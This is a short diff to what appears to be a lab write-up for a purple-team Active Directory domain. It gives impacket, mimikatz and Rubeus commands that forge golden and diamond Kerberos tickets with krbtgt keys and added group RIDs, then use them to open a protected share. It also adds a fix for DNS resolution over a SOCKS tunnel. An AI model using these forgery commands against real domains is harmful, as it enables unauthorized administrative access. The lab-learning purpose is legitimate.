@@ -14,7 +14,9 @@ authorization data**: a ticket whose PAC lists RID 31337 among its groups.
 
 - **Golden ticket:** `ticketer.py -aesKey <krbtgt AES256> -domain-sid <SID> -domain
   corp.purplelab.internal -user-id 500 -groups 513,512,31337 Administrator`, then
-  `smbclient.py -k -no-pass dc01.corp.purplelab.internal` → `use Vault$`.
+  `smbclient.py -k -no-pass -dc-ip <DC01> dc01.corp.purplelab.internal` → `use Vault$`.
+  Through a SOCKS tunnel the `-dc-ip` is needed: proxychains' `proxy_dns` otherwise
+  answers the KDC lookup by realm name with a made-up address.
   (mimikatz `kerberos::golden ... /groups:513,512,31337`, Rubeus `golden /groups:`.)
 - **Diamond ticket:** Rubeus `diamond /groups:513,512,31337 ...` with krbtgt's
   AES key: a real TGT whose PAC is rewritten and re-signed.
